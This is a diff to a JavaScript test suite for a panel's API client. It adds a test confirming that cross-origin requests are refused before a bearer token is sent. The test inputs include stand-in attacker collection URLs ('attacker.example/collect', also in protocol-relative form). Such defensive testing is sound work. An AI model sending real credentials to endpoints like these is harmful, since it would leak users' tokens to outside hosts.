@@ -12,8 +12,10 @@ const source = fs.readFileSync(
 function loadApi(fetchImpl, token = 'test-token') {
   const window = {};
   const localStorage = { getItem: key => key === 'amo_panel_token' ? token : null };
+  window.location = { href: 'https://panel.example/panel', origin: 'https://panel.example' };
   const context = {
     window,
+    URL,
     localStorage,
     fetch: fetchImpl,
     performance,
@@ -90,4 +92,23 @@ test('request timeout aborts the underlying fetch', async () => {
     return true;
   });
   assert.equal(aborted, true);
+});
+
+
+test('refuses cross-origin requests before sending a bearer token', async () => {
+  let called = false;
+  const api = loadApi(async () => {
+    called = true;
+    return new Response('{"ok":true}', { status: 200 });
+  });
+
+  await assert.rejects(
+    api.get('https://attacker.example/collect'),
+    /拒绝跨域 API 请求/
+  );
+  await assert.rejects(
+    api.get('//attacker.example/collect'),
+    /拒绝跨域 API 请求/
+  );
+  assert.equal(called, false);
 });
